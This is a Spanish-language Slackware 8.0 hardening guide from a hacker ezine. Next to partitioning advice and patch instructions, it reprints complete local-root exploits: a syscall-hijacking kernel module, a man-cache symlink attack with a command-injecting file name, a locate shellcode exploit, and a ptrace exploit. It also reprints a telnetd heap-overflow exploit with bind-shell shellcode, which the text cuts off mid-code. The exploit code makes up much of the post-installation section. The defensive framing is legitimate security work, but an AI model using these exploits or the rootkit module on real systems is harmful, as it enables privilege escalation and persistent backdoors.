@@ -1,0 +1,1922 @@
+JOURNAL: 0ri0n_Team_Venezuela
+TITULO: 4x03: Hardening Slackware • Neperos
+URL: https://www.neperos.com/article/sq0fg8c9137ee6cd
+AUTOR: eZine
+PUBLICADO: 
+
+==============================================================================
+-[ 4x03.txt ]----------------------------------------------------------------
+-[ Hardening Slackware ]---------------------------------------------[ pof ]-
+----------------------------------------------------------[ pau@eSlack.org ]-
+
+  0.- Indice
+  ----------
+
+  1.- Introduccion
+  2.- Particiones
+  3.- Correcciones post-instalacion
+	3.1- Problema con la umask por defecto en kernels < 2.4.6
+		3.1.2.- Problema de permisos en mods245.tgz
+	3.2- Vulnerabilidad en 'man' de Slackware
+	3.3.- Vulnerabilidad en GNU locate
+	3.4.- Vulnerabilidad en Linux Ptrace/Setuid Exec
+	3.5.- Vulnerabilidad en netkit-0.17 telnetd daemon
+	3.6.- Vulnerabilidad en sendmail de Slackware
+  4.- Montar BIND chrooted y setuid
+  5.- Sendmail
+	5.1- SMRSH: Restricted Shell for Sendmail
+	5.2- Ajustes de configuracion
+  n-1.- Otros documentos
+  n.- Licencia
+
+  Por hacer:
+  ----------
+  - Securizacion de Apache
+  - Cambio de permisos por defecto
+  - ...
+
+
+  1.- Introduccion
+  ================
+
+  Este documento intenta ser una guia basica de securizacion de un sistema
+  basado en Slackware 8.0.
+
+  Considero que el documento todavia no esta acabado y falta mucho por hacer,
+  si quieres ver si hay una version nueva, la URL "oficial" del documento es
+  la siguiente: http://pof.eSlack.org/hardening-slack/HARDENING_SLACKWARE.txt
+
+
+  2.- Particiones
+  ===============
+
+  Que tienen que ver las particiones con la seguridad de un sistema? Ahora
+  veremos que particionar correctamente el disco duro puede ahorrarnos un
+  posterior dolor de cabeza.
+
+  Muchas veces habras oido que para instalar linux hay que usar dos
+  particiones, una para el sistema y otra para la swap, pero esto no tiene
+  por que ser asi, tambien puedes utilizar mas particiones. Imagina que un
+  usuario malicioso te llena el directorio /tmp, si tienes el sistema entero
+  en la misma particion habra conseguido dejarte sin espacio con las
+  consecuencias que esto trae (no se podran guardar los logs del sistema por
+  ejemplo!).
+
+  Veamos que directorios cuelgan de la raiz / en una instalacion de
+  Slackware:
+
+
+pau@w0:ñ$ ls -l /
+total 1434
+drwxr-xr-x    2 root     bin          1920 Aug 16  1994 bin/
+drwxr-xr-x    2 root     root          472 Dec 14 05:17 boot/
+drwxr-xr-x    2 root     root           48 Oct  6  1997 cdrom/
+drwxr-xr-x   10 root     root        47464 Dec 15 19:39 dev/
+drwxr-xr-x   12 root     root         2904 Dec 15 21:34 etc/
+drwxr-xr-x   23 root     root          576 Feb 25  2001 home/
+drwxr-xr-x    3 root     root         2392 Dec  8 23:36 lib/
+drwxr-xr-x    2 root     root           48 Oct  6  1997 mnt/
+drwxr-xr-x    4 root     root           96 Sep 20 02:49 opt/
+dr-xr-xr-x   78 root     root            0 Dec 15 20:38 proc/
+drwx--x---   12 root     root          656 Dec 14 22:21 root/
+drwxr-xr-x    2 root     bin          2896 Nov 22 22:04 sbin/
+drwxrwxrwt   16 root     root         1600 Dec 15 23:33 tmp/
+drwxr-xr-x   20 root     root          592 Dec  2 02:16 usr/
+drwxr-xr-x   15 root     root          432 Dec  2  1995 var/
+-rw-r--r--    1 root     root      1396901 Oct 28 02:16 vmlinuz
+pau@w0:ñ$
+
+
+  Bien, ahora pasemos a analizar cuales son los directorios que se podrian
+  llenar facilmente, y estos seran los que posteriormente separaremos en
+  particiones.
+
+  No podemos separar algunos directorios de la raiz, por ejemplo el /etc
+  debe estar ahi ya que contiene ficheros necesarios en el arranque como el
+  /etc/fstab para saber que particiones se van a montar posteriormente o el
+  /etc/inittab que nos indica donde estan los scripts rc.* que se ejecutan
+  en el arranque.
+
+  Los directorios que contienen los binarios basicos del sistema son el /bin
+  y el /sbin, estos tampoco los podemos separar ya que si lo hicieramos no
+  tendriamos acceso a muchos de los comandos que se ejecutan en el arranque,
+  como por ejemplo el comando 'mount' que es llamado desde los rc's para
+  montar las particiones.
+
+  El /lib contiene librerias dinamicas con las cuales se enlazan muchos de
+  los binarios que hay en /sbin o en /bin, por tanto tampoco podremos
+  separarlo de la raiz (a no ser que hayamos recompilado estaticamente todos
+  los binarios que se utilizan durante el arranque).
+
+  El /dev es otro directorio que no podemos separar ya que en el se
+  encuentran los dispositivos que utilizamos en el arranque (las otras
+  particiones son ficheros dentro de /dev).
+
+  El /proc es un sistema de ficheros virtual, que no ocupa espacio y por
+  tanto tampoco tiene sentido separarlo de la particion raiz.
+
+  Hasta aqui hemos visto todo lo que tiene que colgar de la /, si os fijais
+  todos son directorios a los cuales solo tiene acceso de escritura el root,
+  por tanto no hay peligro de que se "llenen" si dejamos suficiente espacio
+  para la raiz cuando particionamos, ya que raramente van a aumentar su
+  tamaño una vez instalado el sistema.
+
+  El directorio /mnt o el /cdrom suelen estar vacios, ya que se usan como
+  punto de montaje para otros dispositivos, por lo tanto no hace falta
+  tampoco separarlos de la raiz.
+
+  En el directoio /boot almacenamos los kernels binarios que recompilamos,
+  que generalmente no ocupan mas de 600k. El /boot puede estar en la raiz o
+  puede estar en una particion separada, aunque como los usuarios no tienen
+  acceso de escritura en el lo podemos dejar tranquilamente en la raiz.
+
+  El resto de directorios los podemos separar en particiones. Hay que tener
+  en cuenta que solo podemos hacer 4 particiones primarias, y si queremos
+  hacer mas tendremos que crear una particion extendida y hacer particiones
+  logicas dentro de esa partcion.
+
+  En el directorio /home se guardan los HOMEs de los usuarios, o la raiz del
+  servidor ftp (/home/ftp/) y suele ser el que mas crece de todos, por ello
+  deberemos montarlo sobre una particion bastante grande en funcion del
+  espacio que dispongamos en nuestro disco duro.
+
+  El directorio /usr es un caso un poco especial, sobre el se instalan la
+  mayoria de programas y aplicaciones que instalamos en forma de paquete, y
+  contiene el directorio /usr/local en el que se instalan los programas que
+  compilamos en la maquina local, por tanto es bueno crear una particion
+  para /usr y otra para /usr/local, aunque lo podemos dejar todo en una si
+  no queremos hacer tantas particiones. En principio no es peligroso ya que
+  los usuarios no tienen acceso de escritura sobre el ni ninguno de sus
+  subdirectorios.
+
+  El directorio /opt se reserva para software 'opcional', en Slackware se
+  instalan las series de paquetes de KDE y GNOME sobre este directorio, y
+  tambien es posible que nos encontremos con alguna otra aplicacion que se
+  instale ahi y no forme parte de Slackware (por ejemplo StarOffice o JDK de
+  IBM). Podemos hacerle una particion a parte o por ejemplo usar la misma que
+  hemos hecho para el /usr linkando el /opt a /usr/opt.
+
+  El directorio /var es un directorio que puede variar muy facilmente de
+  tamaño. El mail de los usuarios esta almacenado ahi, tambien los logs del
+  sistema o la cola de impresion, por tanto debemos dejar tambien una
+  cantidad de espacio considerable a la particion que dediquemos a /var. Hay
+  que ir con cuidado por que se podria llenar rapidamente ya que los usuarios
+  pueden escribir en el de forma directa (/var/tmp) o incluso llegar a
+  llenarlo sin tener acceso shell a la maquina (correo, logs, etc...).
+
+  El directorio /tmp debe estar tambien en una particion separada, ya que
+  cualquier usuario puede llenarlo facilmente al tener permisos de escritura
+  sobre el.
+
+  Y por ultimo, el directorio /root por que es conveniente montarlo en una
+  particion separda? Imaginemos (*dios no lo quiera*) que alguien consigue
+  ilegalmente acceso de root a la maquina. Si solo montamos la particion de
+  /root cuando el root entra en el sistema y la desmontamos cuando el root
+  sale, el atacante se encontrara el directorio del root vacio y no le dara
+  mas importancia. Evidentemente si es root podra montarlo, pero antes se le
+  tiene que ocurrir que el directorio no esta montado. Si ponemos la
+  particion de root la ultima, es dificil que el atacante se de cuenta si no
+  hace un fdisk.
+
+  Para ver un poco mas claro, pongo como ejemplo la forma en que tengo
+  montadas las particiones en mi maquina:
+
+pau@s0:/$ df -h
+Filesystem            Size  Used Avail Use% Mounted on
+/dev/hda1             191M   74M  117M  39% /
+/dev/hda2             2.8G  796M  2.0G  28% /usr
+/dev/hda4              31G   20G   11G  63% /home
+/dev/hda5             2.8G  519M  2.2G  19% /var
+/dev/hda7             289M   40M  249M  14% /tmp
+/dev/hda8             289M  148M  141M  51% /root
+
+pau@s0:/$ cat /etc/fstab
+/dev/hda6       swap      swap          defaults            0   0
+/dev/hda1       /         reiserfs      defaults            1   1
+/dev/hda2       /usr      reiserfs      defaults            1   1
+/dev/hda4       /home     reiserfs      defaults,usrquota   1   1
+/dev/hda5       /var      reiserfs      defaults,usrquota   1   1
+/dev/hda7       /tmp      reiserfs      defaults,usrquota   1   1
+noe             /dev/pts  devpts        gid=5,mode=620      0   0
+none            /proc     proc          defaults            0   0
+pau@s0:/$
+
+
+  Fijate que las particiones en las que los usuarios pueden escribir tienen
+  el parametro 'usrquota' en el fstab, asi puedo asignar una quota maxima de
+  espacio en cada particion para cada usuario evitando que la particion se
+  llene.
+
+  Otra cosa a tener en cuenta es que la particion del root (/dev/hda8) no
+  aparece en el fstab, ya que solo la monto cuando me logueo como root.
+
+
+  3.- Correcciones post-instalacion
+  =================================
+
+  Hay varios problemas de seguridad en la instalacion por defecto de
+  Slackware 8 'out of the box' como se suele decir. Ahora paso a nombrar los
+  fallos conocidos hasta el momento de escribir este documento y la forma de
+  solucionarlos.
+
+
+  3.1.- Problema con la umask por defecto en kernels < 2.4.6
+  -----------------------------------------------------------
+
+  La umask es la mascara de permisos para la creacion de ficheros. Con el
+  comando umask podemos variar los permisos con los que por defecto se
+  crearan los nuevos ficheros.
+
+  Slackware 8 viene con la posibilidad de instalar sobre 2.2.19 o 2.4.5, si
+  instalamos 2.2.19 no estaremos afectados, pero si instalamos 2.4.5 si.
+
+  El problema aparece en los kernels inferiores a 2.4.6 donde no esta
+  establecido el valor de la umask por defecto y se toma como valor 0000.
+
+  Como en los scripts de arranque no se setea la umask se asume la que pone
+  el kernel por lo que los ficheros creados A PARTIR DEL PRIMER ARRANQUE
+  tienen permisos 777 (lectura, escritura y ejecucion para todo el mundo).
+
+  Si ya tienes instalada tu slackware comprueba los permisos de los ficheros
+  que se crean despues del arranque:
+
+# find / -type f -perm 777 2>/dev/null
+
+  Veras que tienes mal los permisos de ficheros creados dentro de /var/run o
+  el /etc/random-seed, etc...
+
+  Para solucionar el problema hay que linkar el /sbin/initscript-sample a
+  /sbin/initscript o setear la umask en el /etc/rc.d/rc.S.
+
+
+ Submitted by  : Josh (josh@pulltheplug.com), lockdown
+                (lockdown@lockeddown.net) on July 16th, 2001
+ Vulnerability : /lib/modules/2.4.5/modules.dep
+ Tested On     : Slackware 8.0. 2.4.5
+ Local         : Yes
+ Remote        : No
+ Temporary Fix : umask 022 at the top of all your startup scripts
+ Target        : root
+ Big thanks to : slider, lamagra, zen-parse
+ Greets to     : alpha, fr3n3tic, omega, eazyass, remmy, RedPen, banned-it,
+                 cryptix, s0ttle, xphantom, qtip, tirancy, Loki,
+                 falcon-networks.com.
+
+ The 2.4.x kernels starting with 2.4.3 (i think) have, after
+ load, left a umask of 0000.  This forces any files created in the bootup
+ scripts, without the command `umask 022` issued to be world writeable.
+ In slackware, files include /var/run/utmp and /var/run/gpm.pid.  This same
+ vulnerability is responsible for creating /lib/modules/`uname -r`/modules.dep
+ world writeable.  With this file world writeable, all an intruder need do is
+ put something like the following in /lib/modules/`uname -r`/modules.dep
+ assuming the system's startup scripts modprobe lp:
+
+ /lib/modules/2.4.5/kernel/drivers/char/lp.o:  /tmp/alarm.o
+
+ /tmp/alarm.o:
+
+ where the alarm.o module is:
+
+[++] c0de/alarm.c
+
+#include <linux/config.h>
+#include <linux/module.h>
+#include <linux/version.h>
+#include <linux/types.h>
+#include <asm/segment.h>
+#include <asm/unistd.h>
+#include <linux/dirent.h>
+#include <sys/syscall.h>
+#include <sys/sysmacros.h>
+
+#include <linux/sched.h>
+
+#include <linux/errno.h>
+#include <linux/fs.h>
+#include <linux/kernel.h>
+
+extern void* sys_call_table[];
+
+unsigned int (*old_alarm) (unsigned int seconds);
+unsigned int hacked_alarm (unsigned int seconds);
+
+unsigned int hacked_alarm(unsigned int seconds)
+{
+           if(seconds == 454) {
+                current->uid = 0;
+                current->euid = 0;
+                current->gid = 0;
+                current->egid = 0;
+                return 0;
+            }
+   return old_alarm(seconds);
+}
+
+int init_module(void) {
+ old_alarm=sys_call_table[SYS_alarm];
+ sys_call_table[SYS_alarm] = hacked_alarm;
+ return 0;
+}
+
+[--]
+
+
+ Client:
+
+[++] c0de/uclient.c
+
+#include <stdio.h>
+#include <unistd.h>
+
+int main(void)
+{
+  alarm(454);
+  execl("/bin/sh", "sh", NULL);
+}
+
+[--]
+
+which will, when the module is loaded, execute a shell as root.
+
+
+And of course with /var/run/utmp writeable, users can delete or in
+other ways manipulate their logins as they appear in
+w/who/finger/getlogin(), etc.
+
+
+  3.1.2.- Problema de permisos en mods245.tgz
+  -------------------------------------------
+
+  Debido al bug de la umask, el paquete mods245.tgz de la serie a1 en
+  Slackware 8 que contiene los modulos del kernel 2.4.5 tiene varios
+  ficheros con permisos de escritura para todo el mundo.
+
+  Para solucionarlo basta con ejecutar el siguiente comando:
+
+# chmod 644 /lib/modules/2.4.5/modules.*
+
+
+  3.2- Vulnerabilidad en 'man' de Slackware
+  -----------------------------------------
+
+  Slackware 8.0 tienen los permisos de /var/man/cat* puestos a 1777, esto
+  permite a un usuario local crear ficheros en el directorio usado para el
+  cache de las paginas man formateadas. Es posible que un usuario cree un
+  fichero de cache que contenga codigo malicioso causando la ejecucion de
+  codigo arbitrario cuando otro usuario (o el root!) vea la pagina man
+  correspondiente al fichero de cache.
+
+  Los directorios /var/man/cat* se utilizan para guardar una copia de las
+  paginas man correctamente formateadas una vez se ha visualizado por
+  primera vez, asi si se vuelve a hacer un man del mismo comando no habra
+  que formatearlas de nuevo.
+
+  Esto tenia sentido hace años, cuando formatear una pagina man en un 386
+  tardaba un minuto, pero con los procesadores que utilizamos ahora se puede
+  omitir la cache de las paginas man formateadas.
+
+  Para solucionar el problema basta con cambiar los permisos de los
+  directorios /var/man/cat* para que los usuarios no puedan escribir en el
+  directorio de la cache.
+
+  Exploit incluido:
+
+
+Submitted by  : Josh (josh@pulltheplug.com), lockdown (lockdown@lockeddown.net)
+                zen-parse (zen-parse@gmx.net)
+Vulnerability : /usr/bin/man
+Tested On     : Slackware 8.0 and before.
+Local         : Yes
+Remote        : No
+Temporary Fix : chmod 700 /var/man/cat*
+Target        : root or any other user that uses man
+Greets to     : alpha, fr3n3tic, omega, eazyass, remmy, RedPen, banned-it,
+                slider, cryptix, s0ttle, xphantom, qtip, Sultrix, Defiance,
+                Insane, rusko, falcon-networks.com.
+See also      : http://www.securityfocus.com/vdb/?id=2815
+
+
+Slackware 8.0 and previous issues of Slackware are released with
+/var/man/cat*/ chmod 1777:
+
+drwxrwxrwt 2 root root 4096 Jul 11 11:03 cat*/
+
+Since these directories are world writeable we can create symlinks there
+like so:
+
+`ln -s "/usr/man/man7/man.7.gz;cd;cd ..;cd ..;cd ..;cd ..;cd tmp;export PATH=.
+;script;man.7"
+/var/man/cat7/man.7.gz`
+
+When `/usr/bin/man man` is executed by root, it will create
+/var/man/cat7/man.1.gz.  The symlink forces it to create a file in
+/usr/man/man7 named:
+"/usr/man/man7/man.7.gz;cd;cd ..;cd ..;cd ..;cd ..;cd tmp;exportPATH=.;
+script;man.7.gz."
+
+/usr/bin/man will then execute /tmp/script which contains:
+
+[++] c0de/script.c
+
+#include <stdio.h>
+#include <unistd.h>
+#include <sys/types.h>
+#include <sys/stat.h>
+#include <sys/wait.h>
+#include <errno.h>
+
+int main()
+{
+  FILE *fil;
+  mode_t perm = 06711;
+
+  if(!getuid()) {
+    fil = fopen("/tmp/bleh.c","w");
+    fprintf(fil,"%s\n","#include <unistd.h>");
+    fprintf(fil,"%s\n","#include <stdio.h>");
+    fprintf(fil,"%s\n","int main() {");
+    fprintf(fil,"%s\n","setreuid(0,0);setregid(0,0);");
+    fprintf(fil,"%s\n","execl(\"/bin/su\",\"su\",NULL);");
+    fprintf(fil,"%s\n","return 0; }");
+    fclose(fil);
+    system("/usr/bin/gcc -o /tmp/bleh /tmp/bleh.c");
+    unlink("/tmp/bleh.c");
+    chmod("/tmp/bleh", perm);
+  }
+   execl("/usr/bin/man","man","/usr/man/man7/man.7.gz",NULL);
+   return 0;
+}
+
+[--]
+
+
+With the above code compiled in /tmp/script, if root were to run `man man`, a
+suid shell would be left in /tmp/bleh.
+
+--- cut here ---
+
+
+  3.3.- Vulnerabilidad en GNU locate
+  ----------------------------------
+
+  Una vulnerabilidad en GNU locate permite a un atacante forzar la ejecucion
+  de codigo arbitrario cuando un usuario utilice el comando locate, incluido
+  en el paquete findutils.tgz de Slackware 8.
+
+  Para solucionar el problema instalar slocate y eliminar el crontab del
+  usuario nobody.
+
+  Ver: http://www.geekreview.org/slocate
+
+
+  Exploit incluido:
+
+--- cut here ---
+
+Submitted by  : Josh (josh@viper.falcon-networks.com), lockdown
+                (lockdown@lockeddown.net), zen-parse (zen-parse@gmx.net)
+Vulnerability : /usr/bin/locate (findutils-4.1 and before)
+Tested On     : Slackware 8.0, Slackware 7.1
+Local         : Yes
+Remote        : No
+Fix           : Update to slocate
+Target        : root or any other user that runs locate
+Requires      : UID nobody
+Greets to     : alpha, fr3n3tic, omega, eazyass, Remmy, RedPen, banned-it,
+                slider, cryptix, s0ttle, xphantom, qtip, tirancy,
+                Defiance, KraZee, synexic, Insane, rusko,
+                falcon-networks.com, mp3.com/cosv.
+Other Stuff   : We all (individually) need jobs.  E-mail the contact
+                people with [WE HAVE A JOB FOR YOU] in the subject.
+
+In slackware, and possibly other distributions, it is possible to
+modify the locate database if one were to obtain UID nobody.  This allows
+locate to act as a sort of 'trojan' having anyone who executes it
+unknowingly execute potentially malicious code.
+
+It works by taking advantage of the fact locate accepts old
+format databases. LOCATEDB_OLD_ESCAPE (char 30) is followed by an offset,
+stored in a signed integer, for how many characters to add to the current
+character pointer in the path. It doesn't perform any sanity checking of
+the input. This exploit tells it to move the pointer back a long way,
+back past the beginning of the string, all the way to the GOT address for
+exit() which then gets the address of the shellcode added, and the
+program then runs out of database and executes our code.
+        There is also probably a similar vulnerability in the new format.
+
+P.S. dies: If you see this e-mail josh@viper.falcon-networks.com
+
+
+[++] c0de/slocale.c
+
+#include <stdio.h>
+
+char shellcode[] =
+   "\xeb\x18\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46"
+   "\x0c\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xb0\x0b\xcd\x80"
+   "\xe8\xe3\xff\xff\xff/tmp/xx";
+char putshell[] =
+   "\x14\x84\x85\x86\x87\x88\x89\x8a\x8b\x8c"
+   "\x8d\x8e\x8f\x90\x91\x92\x93\x94\x95\x96";
+
+int main(void)
+{
+   int i;
+   int z0=0; int addr=0x0804a970;
+   int z1=0; int addr2=-626;
+   int z2=0; int addr3=addr+6;
+   printf("%s", &addr);
+   printf("%s", &addr3);
+   printf("%s",shellcode);
+   fflush(stdout);
+   for(i=46;i<256;i++) putchar('A');
+   printf("%s", putshell);
+   fflush(stdout);
+   putchar(0);
+   putchar(30);
+   printf("%s", &addr2);
+   printf("\x82\x83");
+   fflush(stdout);
+}
+
+
+[--]
+
+--- cut here ---
+
+
+  3.4.- Vulnerabilidad en Linux Ptrace/Setuid Exec
+  ------------------------------------------------
+
+  Rafal Wojtczuk encontro dos vulnerabilidades presentes en versiones
+  anteriores a la 2.2.19 (incluida) y 2.4.9 (incluida) mediante las cuales
+  es posible obtener privilegios de root.
+
+  Slackware 8 viene con kernel 2.2.19 y kernel 2.4.5 que son vulnerables a
+  este fallo.
+
+  Para solucionar el problema basta con actualizar el kernel a la version
+  2.2.20 o 2.4.12.
+
+  Exploit incluido:
+
+--- cut here (ptrace-exp.c) ---
+
+[++] c0de/ptrace-exp.c
+
+/* by Nergal */
+#include <stdio.h>
+#include <sys/ptrace.h>
+#include <fcntl.h>
+#include <sys/ioctl.h>
+void ex_passwd(int fd)
+{
+	char z;
+	if (read(fd, &z, 1) <= 0) {
+		perror("read:");
+		exit(1);
+	}
+	execl("/usr/bin/passwd", "passwd", 0);
+	perror("execl");
+	exit(1);
+}
+void insert(int pid)
+{
+	char buf[100];
+	char *ptr = buf;
+	sprintf(buf, "exec ./insert_shellcode %i\n", pid);
+	while (*ptr && !ioctl(0, TIOCSTI, ptr++));
+}
+
+
+main(int argc, char **argv)
+{
+	int res, fifo;
+	int status;
+	int pid, n;
+	int pipa[2];
+	char buf[1024];
+	pipe(pipa);
+	switch (pid = fork()) {
+	case -1:
+		perror("fork");
+		exit(1);
+	case 0:
+		close(pipa[1]);
+		ex_passwd(pipa[0]);
+	default:;
+	}
+
+
+	res = ptrace(PTRACE_ATTACH, pid, 0, 0);
+	if (res) {
+		perror("attach");
+		exit(1);
+	}
+	res = waitpid(-1, &status, 0);
+	if (res == -1) {
+		perror("waitpid");
+		exit(1);
+	}
+	res = ptrace(PTRACE_CONT, pid, 0, 0);
+	if (res) {
+		perror("cont");
+		exit(1);
+	}
+	fprintf(stderr, "attached\n");
+	switch (fork()) {
+	case -1:
+		perror("fork");
+		exit(1);
+	case 0:
+		close(pipa[1]);
+		sleep(1);
+		insert(pid);
+		do {
+			n = read(pipa[0], buf, sizeof(buf));
+		} while (n > 0);
+		if (n < 0)
+			perror("read");
+		exit(0);
+	default:;
+	}
+	close(pipa[0]);
+
+	dup2(pipa[1], 2);
+	close(pipa[1]);
+	/* Decrystallizing reason */
+	setenv("LD_DEBUG", "libs", 1);
+	/* With strength I burn */
+	execl("/usr/bin/newgrp", "newgrp", 0);
+}
+[--]
+
+--- cut here ---
+
+--- cut here (insert_shellcode.c) ---
+
+[++] c0de/insert_shellcode.c
+
+/* by Nergal */
+#include <stdio.h>
+#include <sys/ptrace.h>
+struct user_regs_struct {
+	long ebx, ecx, edx, esi, edi, ebp, eax;
+	unsigned short ds, __ds, es, __es;
+	unsigned short fs, __fs, gs, __gs;
+	long orig_eax, eip;
+	unsigned short cs, __cs;
+	long eflags, esp;
+	unsigned short ss, __ss;
+};
+/* spiritual black dimension */
+
+char hellcode[] =
+    "\x31\xc0\xb0\x31\xcd\x80\x93\x31\xc0\xb0\x17\xcd\x80"
+    "\xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b"
+    "\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd"
+    "\x80\xe8\xdc\xff\xff\xff/bin/sh";
+
+#define ADDR 0x00125000
+main(int argc, char **argv)
+{
+	int status;
+	int i, wpid, pid = atoi(argv[1]);
+	struct user_regs_struct regs;
+	if (ptrace(PTRACE_GETREGS, pid, 0, &regs)) {
+		perror("PTRACE_GETREGS");
+		exit(0);
+	}
+	regs.eip = ADDR;
+	if (ptrace(PTRACE_SETREGS, pid, 0, &regs))
+		exit(0);
+	for (i = 0; i <= strlen(hellcode) + 5; i += 4)
+		ptrace(PTRACE_POKETEXT, pid, ADDR + i,
+		    *(unsigned int *) (hellcode + i));
+	//  kill (pid, SIGSTOP);
+	if (ptrace(PTRACE_DETACH, pid, 0, 0))
+		exit(0);
+	close(2);
+	do {
+		wpid = waitpid(-1, &status, 0);
+		if (wpid == -1) {
+			perror("waitpid");
+			exit(1);
+		}
+	} while (wpid != pid);
+}
+
+[--]
+
+--- cut here ---
+
+  Para explotar la vulnerabilidad del kernel se necesita un binario setuid
+  root que ejecute un binario definido por el usuario (o una shell). El
+  exploit utiliza /usr/bin/newgrp que funciona en la mayoria de
+  distribuciones, pero en Slackware los campos de passwords de /etc/group
+  estan vacios y newgrp pide un password.
+
+  Para explotar la vulnerabilidad en Slackware se puede usar el comando 'su',
+  ya que esta compilado sin soporte PAM y ejecuta una shell de usuario.
+
+
+  3.5.- Vulnerabilidad en netkit-0.17 telnetd daemon
+  --------------------------------------------------
+
+  El demonio de telnet netkit-0.17 que usa Slackware contiene un
+  desbordamiento de buffer que puede ser explotado de forma remota para
+  conseguir acceso de root.
+
+  Estan disponibles los paquetes actualizados para Slackware 8.0 y 7.1 en:
+
+  ftp.slackware.com/pub/slackware/slackware-8.0/patches/packages/tcpip1.tgz
+  ftp.slackware.com/pub/slackware/slackware-8.0/patches/patches/telnetd.tgz
+  ftp.slackware.com/pub/slackware/slackware-7.1/patches/packages/tcpip1.tgz
+  ftp.slackware.com/pub/slackware/slackware-7.1/patches/packages/telnetd.tgz
+
+  Exploit incluido:
+
+--- cut here (zp-exp-telnetd.c) ---
+
+[++] c0de/zp-exp-telnetd.c
+
+#include <unistd.h>
+#include <sys/types.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <netdb.h>
+#include <stdio.h>
+#include <fcntl.h>
+
+/*********************************************************************
+       Proof of concept netkit-0.17-7 local root exploit.
+
+ Exploits buffer overflow in the AYT handling of in.telnetd,
+ due to bad logic in the handling of snprintf(), and
+
+      TESO advisory details were enough to allow me to put
+        controlable addresses in arbitary heap locations.
+
+    Heap based exploit. Overflow allows rewriting of some heap
+     data, which allowed me to put a new heap structure in the
+          input buffer, which let me do whatever I want.
+
+'traceroute exploit story -  By Dvorak, Synnergy Networks' was very
+ helpful. Also malloc.c was good.
+
+*********************************************************************/
+/*
+                         Notes about exploit
+
+1) RedHat 7.0, exploiting localhost
+2) hostname is clarity.local
+3) It probably won't work without at least a different setting for
+   the --size option, and probably the --name option as well. The
+   --name arguemnt  is the hostname part of the string that gets
+   returned by the AYT command, which may be different to the name
+   of the address you are connecting to..
+4) There are a lot of things that use the heap, making the size
+   depend on alot of factors.
+
+5) You will might need to change some (or all) of the offsets.
+   This program does allow you to brute force, if the hostname returned
+   by the AYT command is not a multiple of 3 letters long.
+
+ It is also possibly (at least according to some quick testing I did)
+ exploitable on some (all?) servers with names that are multiples of three
+ letters long, using the Abort Output command to add 2 characters to the
+ output length, and exploit the heap in a similar manner to this method.
+
+ (You can only directly put user controlable characters in 2 out of 3
+ locations (ie: no AO will give you a multiple of 3 bytes on the heap, AO
+ will give you 2 more than a multiple of 3 bytes) with controllable
+ characters, but when you count the null added by the netoprintf(), and use
+ 0 as an option to a do or will, you can sometimes create valid chunks that
+ point to locations you can control. I have only tested this method with a
+ simulation, but it seems it would probably work with the telnetd as well.
+ I will look into it when I have time. Maybe.)
+
+
+                       .  .  _  _   _  _ .  .     _  _  _ .  .
+ |_  _|_ _|_  _ .  / / |\/| |_| _| |  | ||\/|  / |  | ||_ |  |
+ | |  |   |  |_|. / /  |  | |   _|.|_ |_||  | /  |_ |_| _| \/
+             |
+ *********************************************************************/
+
+
+#define SERVER_PORT 23
+#define ENV 18628
+
+int offset12[] = {
+// netibuf[343]->the chunk start.
+  -4, 0xaa,
+  -5, 0xbb,
+  -6, 0xcc,
+  -7, 0x10,
+  -9, 0xdd,
+  -10, 0x68,
+  -12, 0xee,
+  -13, 0x88,
+  -14, 0x99,
+  0, 0x00
+};
+
+int offset3[]={
+-1,0x00,
+0,0
+};
+
+int *offsets=offset12;
+
+
+int dalen = 0;
+int big;
+int small;
+int mipl = 0;
+int ninbufoffset;
+char spinchars[] = "/|\\-";
+
+char tosend[] = {
+  0xff, 0xfd, 0x03, 0xff, 0xfb, 0x18, 0xff, 0xfb, 0x1f, 0xff, 0xfb, 0x20,
+  0xff, 0xfb, 0x21, 0xff, 0xfb, 0x22, 0xff, 0xfb, 0x27, 0xff, 0xfd, 0x05,
+  0xff, 0xfb, 0x23, 0
+};
+
+char lamagra_bind_code[] =
+// the NOPs are my part... to jump over the modified places,
+// without me having to take a look to see where they are.
+// Modified to listen on 7465 == TAGS and work thru TELNET protocol.
+  "\x90\xeb\x20\x90\x90\xeb\x20\x90\x90\xeb\x20\x90\x90\xeb\x20\x90\x90"
+  "\xeb\x20\x90\x90\xeb\x20\x90\x90\xeb\x20\x90\x90\xeb\x20\x90\x90"
+  "\xeb\x20\x90\x90\xeb\x20\x90\x90\xeb\x20\x90\x90\xeb\x20\x90\x90"
+  "\xeb\x20\x90\x90\xeb\x20\x90\x90\xeb\x20\x90\x90\xeb\x20\x90\x90"
+  "\xeb\x20\x90\x90\xeb\x20\x90\x90\xeb\x20\x90\x90\xeb\x20\x90\x90"
+  "\xeb\x20\x90\x90\xeb\x20\x90\x90\xeb\x20\x90\x90\xeb\x20\x90\x90"
+  "\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90"
+  "\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90"
+  "\x89\xe5\x31\xd2\xb2\x66\x89\xd0\x31\xc9\x89\xcb\x43\x89\x5d\xf8"
+  "\x43\x89\x5d\xf4\x4b\x89\x4d\xfc\x8d\x4d\xf4\xcd\x80\x31\xc9\x89"
+  "\x45\xf4\x43\x66\x89\x5d\xec\x66\xc7\x45\xee\x1d\x29\x89\x4d\xf0"
+  "\x8d\x45\xec\x89\x45\xf8\xc6\x45\xfc\x10\x89\xd0\x8d\x4d\xf4\xcd"
+  "\x80\x89\xd0\x43\x43\xcd\x80\x89\xd0\x43\xcd\x80\x89\xc3\x31\xc9"
+  "\xb2\x3f\x89\xd0\xcd\x80\x89\xd0\x41\xcd\x80\xeb\x18\x5e\x89\x75"
+  "\x08\x31\xc0\x88\x46\x07\x89\x45\x0c\xb0\x0b\x89\xf3\x8d\x4d\x08"
+  "\x8d\x55\x0c\xcd\x80\xe8\xe3"
+  "\xff\xff\xff\xff\xff\xff/bin/sh";
+
+char *shellcode = lamagra_bind_code;
+
+int sock;                       /* fd for socket connection */
+FILE *dasock;                   /* for doing fprint et al   */
+struct sockaddr_in server;      /* the server end of the socket  */
+struct hostent *hp;             /* Return value from gethostbyname() */
+char buf[40960];                /* Received data buffer */
+char sock_buf[64 * 1024];       /* Received data buffer */
+
+char daenv[10000];
+char oldenv[10000];
+
